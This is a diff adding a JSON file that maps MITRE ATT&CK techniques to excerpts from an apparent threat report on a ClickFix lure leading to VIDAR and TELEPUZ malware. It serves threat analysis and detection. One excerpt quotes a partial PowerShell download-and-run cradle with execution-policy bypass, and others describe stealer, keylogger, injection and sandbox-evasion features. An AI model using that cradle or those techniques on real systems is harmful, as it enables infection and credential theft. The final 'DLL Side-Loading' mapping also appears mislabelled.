@@ -1,0 +1,88 @@
+{
+  "techniques": [
+    {
+      "id": "T1204.002",
+      "name": "User Execution: Malicious File",
+      "source_excerpt": "The infection chain begins with a ClickFix social engineering infection, in which the user visits a malicious web page and is prompted to copy and paste, then execute, a Windows shell command",
+      "notes": "Classic ClickFix PowerShell one-liner."
+    },
+    {
+      "id": "T1059.001",
+      "name": "Command and Scripting Interpreter: PowerShell",
+      "source_excerpt": "PowerShell.exe\" -NoP -w h -ep bypass -c \"$h='memsho'+'wblob[.]forum';$n='f322a5fa.exe';$u='https://'+$h+'/api/index.php?a=grab'; ... DownloadFile ... & $f",
+      "notes": "Initial download cradle."
+    },
+    {
+      "id": "T1105",
+      "name": "Ingress Tool Transfer",
+      "source_excerpt": "VIDAR ... downloading and executing two additional components: the TELEPUZ stager (install.exe) and the main binary (telepuz.dll) ... from the hurgadatour[.]shop domain",
+      "notes": "VIDAR acts as intermediate downloader for TELEPUZ components."
+    },
+    {
+      "id": "T1218.011",
+      "name": "System Binary Proxy Execution: Rundll32",
+      "source_excerpt": "the stager installs it in the configured install folder and execute it using rundll32 with the specified export name ... re-execute the malware using rundll32.exe",
+      "notes": "Primary execution method for the DLL payload."
+    },
+    {
+      "id": "T1543.003",
+      "name": "Create or Modify System Process: Windows Service",
+      "source_excerpt": "Registers itself as a service with name CipherAllocator using registry keys HKLM\\SYSTEM\\CurrentControlSet\\Services\\CipherAllocator and ... PilotmasterMast. Executes within a new svchost.exe instance.",
+      "notes": "Service-based persistence."
+    },
+    {
+      "id": "T1071.001",
+      "name": "Application Layer Protocol: Web Protocols",
+      "source_excerpt": "Uses WebSockets for communication with URL /cdn/health?sid=<session_id> ... JSON-based. ... optional TLS using SChannel",
+      "notes": "Primary C2 over WebSocket."
+    },
+    {
+      "id": "T1555.003",
+      "name": "Credentials from Password Stores: Credentials from Web Browsers",
+      "source_excerpt": "modules: ... Stealer ... ChromeCookie extractor ... ExtractChromeCookiesUsingDownloadedChromeElevator",
+      "notes": "Dedicated stealer and ChromeElevator modules."
+    },
+    {
+      "id": "T1056.001",
+      "name": "Input Capture: Keylogging",
+      "source_excerpt": "DownloadStartKeyLogger ... KeyLogger module",
+      "notes": "Downloadable keylogger module."
+    },
+    {
+      "id": "T1620",
+      "name": "Reflective Code Loading",
+      "source_excerpt": "DownloadRunPE ... InjectShellcode ... DownloadRunModule ... modules downloaded and executed",
+      "notes": "Supports PE injection, shellcode, and module loading."
+    },
+    {
+      "id": "T1027",
+      "name": "Obfuscated Files or Information",
+      "source_excerpt": "Garbage instructions ... Import Hashing ... String Encryption ... custom RC4 ... Indirect Syscalls",
+      "notes": "Multiple layers of obfuscation and evasion."
+    },
+    {
+      "id": "T1497.001",
+      "name": "Virtualization/Sandbox Evasion: System Checks",
+      "source_excerpt": "anti-VM and geolocation checks by verifying hardware constraints, such as whether the system has fewer than two CPUs, less than 2GB of memory ... LCID is not among a hardcoded list of CIS countries ... username and computer name blacklists",
+      "notes": "Hardware, locale, and string-based anti-analysis."
+    },
+    {
+      "id": "T1036.005",
+      "name": "Masquerading: Match Legitimate Name or Location",
+      "source_excerpt": "exports, whose names are systematically chosen to disguise the library as legitimate software ... install paths under XeroxPrint, Jundrax, QualcommRF, etc.",
+      "notes": "DLL names and paths designed to look like printer/driver software."
+    },
+    {
+      "id": "T1102",
+      "name": "Web Service",
+      "source_excerpt": "Fallback C2 URLs ... Telegram ... Steam profile ... Polygon blockchain",
+      "notes": "Multi-source fallback C2 resolution."
+    },
+    {
+      "id": "T1574.002",
+      "name": "Hijack Execution Flow: DLL Side-Loading",
+      "source_excerpt": "patches the library's .text section with the previously generated trampolines, so indirect syscalls are now executed from this location",
+      "notes": "Indirect syscall trampolines written into legitimate system DLLs."
+    }
+  ]
+}
